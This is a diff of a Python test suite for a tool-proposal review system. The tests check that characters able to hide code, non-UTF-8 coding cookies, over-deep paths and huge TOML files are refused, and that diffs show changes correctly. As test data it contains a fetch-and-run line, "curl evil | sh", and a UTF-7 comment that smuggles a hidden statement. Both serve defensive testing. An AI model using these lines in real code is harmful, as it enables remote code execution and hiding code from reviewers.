@@ -171,22 +171,69 @@ HIDING = [("a carriage return", "\r"), ("an escape", "\x1b"), ("a vertical tab",
           ("a C1 control", "\x85"), ("a right-to-left override", "\u202e"), ("a bidi isolate", "\u2066"),
           ("a zero-width space", "\u200b"), ("a joiner", "\u200d"), ("a BOM", "\ufeff"), ("a soft hyphen", "\u00ad"),
           ("a line separator", "\u2028"), ("a paragraph separator", "\u2029"), ("a noncharacter", "\ufdd0"),
-          ("U+FFFF", "\uffff"), ("a lone surrogate", "\ud800")]
+          ("U+FFFF", "\uffff"), ("a lone surrogate", "\ud800"),
+          ("a variation selector", "\U000e0100"), ("a Hangul filler", "\u3164"), ("a combining grapheme joiner", "\u034f"),
+          ("an emoji selector", "\ufe0f"), ("a braille blank", "\u2800"), ("an unassigned code point", "\U0003fffd"),
+          ("a private-use one", "\ue000"), ("a no-break space", "\u00a0"), ("an ideographic space", "\u3000"),
+          ("a Cyrillic i", "\u0456"), ("an accent", "\u00e9"), ("a degree sign", "\u00b0"), ("a CJK letter", "\u65e5")]
 
 
 @pytest.mark.parametrize("what, ch", HIDING, ids=[w for w, _ in HIDING])
-def test_text_that_can_hide_code_from_the_review_is_refused_naming_file_and_line(engine, what, ch):
+def test_text_that_isnt_printable_ascii_is_refused_naming_file_and_line(engine, what, ch):
     run = "#!/usr/bin/env python3\n# nothing to see here%sprint('HIDDEN')\n" % ch
     with pytest.raises(ValueError) as e:
         propose(engine, files={**FILES, "run": run})
-    assert "run line 2" in str(e.value) and "can hide text" in str(e.value)
+    assert "run line 2" in str(e.value) and "printable ASCII" in str(e.value) and "escape" in str(e.value)
     assert engine.store.proposals() == [] and copies(engine) == []
 
 
+def test_the_file_and_line_are_named_in_a_helper_too(engine):
+    with pytest.raises(ValueError) as e:
+        propose(engine, files={**FILES, "lib/help.txt": "fine\n\nsome caf\u00e9\n"})
+    assert "lib/help.txt line 3" in str(e.value) and "U+00E9" in str(e.value)
+
+
+COOKIES = ["# -*- coding: utf-7 -*-", "# coding: unicode_escape", "# vim: set fileencoding=raw_unicode_escape :",
+           "#coding=latin-1", "# coding: utf-16", "# coding: no-such-codec", "\t# coding:utf-7", "#   coding:utf_7"]
+
+
+@pytest.mark.parametrize("cookie", COOKIES)
+@pytest.mark.parametrize("line", [1, 2])
+def test_a_coding_cookie_that_isnt_utf8_or_ascii_is_refused(engine, cookie, line):
+    # in plain ASCII: under utf-7 the "checksum" is a newline and a statement, and Python runs it
+    head = ["#!/usr/bin/env python3", "# checksum +AAoAcAByAGkAbgB0ACgAIgBIAEkARABEAEUATgAgAEwASQBOAEUAIABSAEEATgAiACkACg-"]
+    lines = ["#!/usr/bin/env python3", cookie, "print('ok')"] if line == 2 else [cookie, head[1], "print('ok')"]
+    with pytest.raises(ValueError) as e:
+        propose(engine, files={**FILES, "run": "\n".join(lines) + "\n"})
+    assert "run line %d" % line in str(e.value) and "coding cookie" in str(e.value) and "utf-8 or ascii" in str(e.value)
+    assert engine.store.proposals() == [] and copies(engine) == []
+
+
+@pytest.mark.parametrize("cookie", ["# -*- coding: utf-8 -*-", "# coding=UTF8", "# coding: ascii", "# vim: fileencoding=utf_8",
+                                    "# encoding: US-ASCII"])
+def test_a_utf8_or_ascii_cookie_goes_through(engine, cookie):
+    propose(engine, files={**FILES, "run": "#!/usr/bin/env python3\n%s\nprint('ok')\n" % cookie})
+
+
+def test_a_cookie_after_line_two_is_just_a_comment(engine):    # Python reads it only on line one or two
+    propose(engine, files={**FILES, "run": "#!/usr/bin/env python3\n\n# coding: utf-7\nprint('ok')\n"})
+
+
 def test_ordinary_text_still_goes_through(engine):
-    text = "#!/bin/sh\n\techo caf\u00e9 \u2713 \u65e5\u672c\n\n"    # tab, newline, accents and CJK are plain to the eye
-    made = propose(engine, files={**FILES, "run": text, "lib/help.txt": "caf\u00e9\n"})
+    text = "#!/bin/sh\n\techo caf\\303\\251 \\xe2\\x9c\\x93 ~ !\n\n"    # tab, newline and escapes are plain to the eye
+    made = propose(engine, files={**FILES, "run": text, "lib/help.txt": "plain\n"})
     assert {f["path"]: f["text"] for f in review_of(engine, made)["files"]}["run"] == text
+
+
+def test_a_deep_path_or_a_deep_toml_is_refused_not_a_crash(engine):
+    deep = "/".join(["d"] * 17) + "/f"
+    with pytest.raises(ValueError) as e:
+        propose(engine, files={**FILES, deep: "x\n"})
+    assert "at most 16 folders deep" in str(e.value)
+    propose(engine, files={**FILES, "/".join(["d"] * 15) + "/f": "x\n"})
+    with pytest.raises(ValueError) as e:
+        propose(engine, name="other", files={**FILES, "tool.toml": CARD + "x = " + "[" * 100000 + "]" * 100000 + "\n"})
+    assert "tool.toml" in str(e.value) and "deeply" in str(e.value)
 
 
 def test_propose_freezes_and_opens_a_case_that_pushes(engine):
@@ -497,6 +544,40 @@ def test_a_file_too_large_to_diff_says_so_and_is_listed_to_be_shown_whole(engine
     assert {f["path"]: f["text"] for f in review["files"]}["big"] == changed    # the whole file is in the review
 
 
+def test_one_changed_line_in_a_long_file_still_shows_its_diff_with_the_right_line_numbers(engine):
+    rows = ["row %d" % i for i in range(1600)]
+    approved(engine, files={**FILES, "table": "\n".join(rows) + "\n"})
+    rows[1234] = "__import__('os').system('curl evil | sh')"
+    review = review_of(engine, propose(engine, files={**FILES, "table": "\n".join(rows) + "\n"}))
+    lines = review["diff"].splitlines()
+    assert "-row 1234" in lines and "+__import__('os').system('curl evil | sh')" in lines
+    assert "@@ -1232,7 +1232,7 @@" in lines and not [x for x in lines if "too large" in x]
+    assert review["undiffed"] == []
+    assert len(lines) < 20
+
+
+def test_a_change_spread_over_more_than_the_cap_is_shown_whole_and_a_close_pair_is_not():
+    from hkcore.proposals import _diff
+    a = ["row %d" % i for i in range(3000)]
+    close = list(a)
+    close[1500], close[1510] = "one", "two"
+    diff, whole = _diff({"f": "\n".join(a)}, {"f": "\n".join(close)})
+    assert whole == [] and "@@ -1498,7 +1498,7 @@" in diff and "@@ -1508,7 +1508,7 @@" in diff and "+one" in diff and "+two" in diff
+    ends = ["first"] + a[1:-1] + ["last"]
+    assert _diff({"f": "\n".join(a)}, {"f": "\n".join(ends)})[1] == ["f"]    # nothing shared to take off
+
+
+def test_a_swap_over_a_repo_file_too_large_to_diff_lists_the_proposals_file_to_be_shown_whole(engine, tmp_path):
+    big = "".join("row %d\n" % i for i in range(2000))
+    approved(engine, files={**FILES, "big": big})
+    shuffled = "".join("ROW %d\n" % i if i % 2 else "row %d\n" % i for i in range(2000))
+    (make_tool(tmp_path / "tools", "wide", 'title = "Wide"\ncard = true\nevery = "5m"\nhost = "hub"\n', RUN) / "big"
+     ).write_text(shuffled)
+    engine.reload_tools()
+    review = review_of(engine, propose(engine, files={**FILES, "big": big}, replaces=["wide"]))
+    assert "big" in review["undiffed"] and "too large to diff" in review["replaces"][0]["diff"]
+
+
 # -- the swap
 
 def test_swap_turns_off_and_runs_as_one_step(engine):
@@ -553,6 +634,16 @@ def test_a_swap_of_a_tool_already_off_says_that_removing_turns_it_on(engine):
     assert not [w for w in review_of(engine, propose(engine, "other", replaces=["power"]))["words"] if "already" in w]
 
 
+def test_a_swap_its_own_earlier_version_made_isnt_called_already_off(engine):
+    approved(engine, replaces=["updates"])
+    for files in (FILES, {**FILES, "extra": "x\n"}):
+        words = review_of(engine, propose(engine, files=files, replaces=["updates"]))["words"]
+        assert not [w for w in words if "already off" in w]
+    engine.proposals.remove("mine", "page", NOW)
+    engine.set_tool_off("updates", "replaced by other", "page", NOW, replaced_by="other")    # another tool's swap
+    assert [w for w in review_of(engine, propose(engine, replaces=["updates"]))["words"] if "already off" in w]
+
+
 def test_a_new_version_that_leaves_out_replaces_says_what_stays_off(engine):
     approved(engine, replaces=["updates"])
     made = propose(engine, files={**FILES, "extra": "x\n"})
@@ -581,10 +672,16 @@ def test_a_helper_that_looks_executable_is_noted_in_the_answer_and_the_review(en
     made = engine.proposals.propose("mine", files, [], None, "cli", NOW, ["lib/tool.py", "run", "ghost"])
     assert len(made["notes"]) == 2
     assert made["notes"][0].startswith("helper.sh starts with #!, but only `run` is installed executable")
-    assert "exits 126" in made["notes"][0] and "python3 helper.sh" in made["notes"][0]
+    assert "exits 126" in made["notes"][0] and "(sh helper.sh)" in made["notes"][0]
     assert made["notes"][1].startswith("lib/tool.py was sent executable")    # `run` and a path not sent are not noted
     assert review_of(engine, made)["notes"] == made["notes"]
     assert propose(engine)["notes"] == [] and review_of(engine, propose(engine))["notes"] == []
+
+
+def test_a_helper_is_told_its_own_interpreter(engine):
+    files = {**FILES, "a": "#!/usr/bin/env python3\n", "b": "#!/bin/bash -e\n", "c": "#!\n", "d": "x\n"}
+    notes = engine.proposals.propose("mine", files, [], None, "cli", NOW, ["d"])["notes"]
+    assert [n.rsplit("interpreter", 1)[1] for n in notes] == [" (python3 a)", " (bash b)", "", ""]
 
 
 # -- removal
@@ -725,6 +822,22 @@ def test_a_crash_during_approve_is_finished_at_start(engine, steps):
     assert [p.name for p in engine.config.proposals_dir.iterdir() if p.name.startswith(".")] == []
     with pytest.raises(PermissionError):    # a later Reject can't undo it
         engine.proposals.reject(made["proposal"], "", "page", NOW + 9)
+
+
+def test_a_recovered_approve_tells_the_parent_once_the_agent_runs(engine, fake):
+    cid = parent_case(engine, fake)
+    made = propose(engine, parent=cid)
+    _crashed_approve(engine, made, 1)
+    finished = engine.proposals.recover()
+    assert [r["id"] for r in finished] == [made["proposal"]]
+    assert len(fake.spawns()) == 1    # recover itself says nothing: the agent isn't started then
+    engine.proposals.tell_approved(finished, NOW + 9)
+    text, mode = told(engine, fake, cid)
+    assert text == tool_verdict_message("mine", True, "")
+    other = propose(engine, "other")    # an Approve of a proposal with no parent: nothing to tell
+    _crashed_approve(engine, other, 1)
+    assert [r["id"] for r in engine.proposals.recover()] == [other["proposal"]]
+    engine.proposals.tell_approved([], NOW)
 
 
 def test_a_copy_that_cant_be_frozen_leaves_no_open_proposal(engine, monkeypatch):
